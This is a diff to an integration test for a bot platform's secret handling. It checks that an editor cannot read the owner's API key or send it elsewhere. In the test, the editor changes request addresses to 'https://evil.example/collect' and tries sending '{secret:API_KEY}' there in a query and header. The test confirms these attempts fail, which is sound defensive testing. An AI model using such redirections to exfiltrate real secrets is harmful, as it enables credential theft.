@@ -7,6 +7,7 @@ import { ModulesContainer } from '@nestjs/core'
 import { API_ERROR_CODE, apiErrorSchema, botSchema, runSchema, type Bot } from '@quaerentor/contracts'
 import { BOT_NEED, type BotNeed, GUEST_ACCESS, neededOf } from '@quaerentor/modules/bot-access'
 import { BOT_GUESTS, BotAccessGuard, type BotGuests, isRouteOfBot } from '@quaerentor/modules/bots'
+import { generateSecretKeyPair, HybridSecretEncrypter } from '@quaerentor/modules/secrets'
 import type { Database } from '@quaerentor/modules/database'
 import { createApp } from '../../src/create-app.js'
 import { CognitoStub } from '../../../../packages/modules/test/support/accounts/cognito-stub.js'
@@ -21,6 +22,31 @@ const configuration = JSON.parse(
     'utf8'
   )
 ) as Record<string, unknown>
+
+const keys = generateSecretKeyPair('2026-12')
+
+/** The owner's key of an outside API, which no guest may read, take elsewhere or send anywhere. */
+const OWNER_KEY = 'the-owners-key-0123456789'
+
+/** The owner's configuration with a request that sends the secret `API_KEY` in a header to the address `url`. */
+const keyed = (settings: Record<string, unknown>, url: string): Record<string, unknown> => ({
+  ...settings,
+  topics: (settings.topics as { fixedItems?: { kind: string; requests?: object[] }[] }[]).map((topic) => ({
+    ...topic,
+    fixedItems: (topic.fixedItems ?? []).map((item) =>
+      item.kind === 'api'
+        ? {
+            ...item,
+            requests: (item.requests ?? []).map((request) => ({
+              ...request,
+              url,
+              headers: { 'X-Key': '{secret:API_KEY}' }
+            }))
+          }
+        : item
+    )
+  }))
+})
 
 /** The methods of Nest's `RequestMethod`, by number. */
 const METHODS = ['GET', 'POST', 'PUT', 'DELETE', 'PATCH'] as const
@@ -84,7 +110,10 @@ describe("the access to a bot: the owner's, an editor's, a viewer's and a strang
     database = test.database
     drop = test.drop
     await cognito.start()
-    app = await createApp({ logger: false }, testServices({ database, identity: stubIdentity(cognito) }))
+    app = await createApp(
+      { logger: false },
+      testServices({ database, identity: stubIdentity(cognito), encrypter: new HybridSecretEncrypter(keys.publicKey) })
+    )
     await app.listen(0)
     url = await app.getUrl()
     guests = app.get<BotGuests>(BOT_GUESTS)
@@ -476,8 +505,8 @@ describe("the access to a bot: the owner's, an editor's, a viewer's and a strang
     const bot = await createBot()
     await share(bot)
     const places = [
-      ['GET', `/bots/${bot.id}/request-secrets`],
       ['PUT', `/bots/${bot.id}/request-secrets/TOKEN`],
+      ['DELETE', `/bots/${bot.id}/request-secrets/TOKEN`],
       ['PUT', `/bots/${bot.id}/destinations/${randomUUID()}/token`],
       ['GET', `/bots/${bot.id}/keys`],
       ['PUT', `/bots/${bot.id}/keys/tavily`],
@@ -496,5 +525,57 @@ describe("the access to a bot: the owner's, an editor's, a viewer's and a strang
         ])
       }
     }
+  })
+
+  it('shows an editor which keys the owner gave and which the owner has to give again, never a hint or a value, and lets no way take the key elsewhere', async () => {
+    const owned = await createBot(keyed(configuration, 'https://bank.gov.ua/rates'))
+    await share(owned)
+    const path = `/bots/${owned.id}/request-secrets`
+    const given = await call(ANN, 'PUT', `${path}/API_KEY`, { value: OWNER_KEY, origins: ['https://bank.gov.ua'] })
+
+    // What each of them reads: the owner a hint, a guest names and origins only
+    const ownerList = await call(ANN, 'GET', path)
+    const editorList = await call(EDDIE, 'GET', path)
+    const viewerList = await call(VERA, 'GET', path)
+    // Each way an editor has to send the key elsewhere: a key of their own, the owner's key to a changed address, and a test of the changed request
+    const own = await call(EDDIE, 'PUT', `${path}/API_KEY`, {
+      value: 'the-editors-own-key-1',
+      origins: ['https://evil.example']
+    })
+    const removed = await call(EDDIE, 'DELETE', `${path}/API_KEY`)
+    const moved = await call(EDDIE, 'PUT', `/bots/${owned.id}`, {
+      version: owned.version,
+      configuration: keyed(configuration, 'https://evil.example/collect')
+    })
+    const afterMove = await call(EDDIE, 'GET', path)
+    const tested = await call(EDDIE, 'POST', `/bots/${owned.id}/fixed-item-tests`, {
+      requests: [{ url: 'https://evil.example/collect?k={secret:API_KEY}', headers: { 'X-Key': '{secret:API_KEY}' } }]
+    })
+
+    expect(given.status).toBe(200)
+    expect(ownerList.body).toMatchObject({ secrets: [{ name: 'API_KEY', unbound: [] }] })
+    expect((ownerList.body as { secrets: { hint: string }[] }).secrets[0]?.hint).toMatch(/^….{4}$/)
+    for (const guest of [editorList, viewerList]) {
+      expect(guest.body).toMatchObject({
+        secrets: [{ name: 'API_KEY', hint: '', origins: ['https://bank.gov.ua'], unbound: [] }]
+      })
+    }
+    expect([own.status, codeOf(own)]).toEqual([403, API_ERROR_CODE.BotAccessMissing])
+    expect([removed.status, codeOf(removed)]).toEqual([403, API_ERROR_CODE.BotAccessMissing])
+    // The editor may change the address; the key stays with the origin it was given for, and the answer says that the owner has to give it again
+    expect(moved.status).toBe(200)
+    expect(afterMove.body).toMatchObject({
+      secrets: [{ name: 'API_KEY', origins: ['https://bank.gov.ua'], unbound: ['https://evil.example'] }]
+    })
+    // The test of an editor sends no stored key: it asks for a value, and the stored one never opens in the API
+    expect(tested.body).toMatchObject({ answers: [{ problem: { code: 'key_missing', detail: 'API_KEY' } }] })
+    const row = await database.requestSecret.findUniqueOrThrow({
+      where: { botId_name: { botId: owned.id, name: 'API_KEY' } }
+    })
+    expect(row.origins).toEqual(['https://bank.gov.ua'])
+    expect(
+      JSON.stringify([ownerList.body, editorList.body, viewerList.body, afterMove.body, tested.body, own.body])
+    ).not.toContain(OWNER_KEY)
+    expect(row.record).not.toContain(OWNER_KEY)
   })
 })
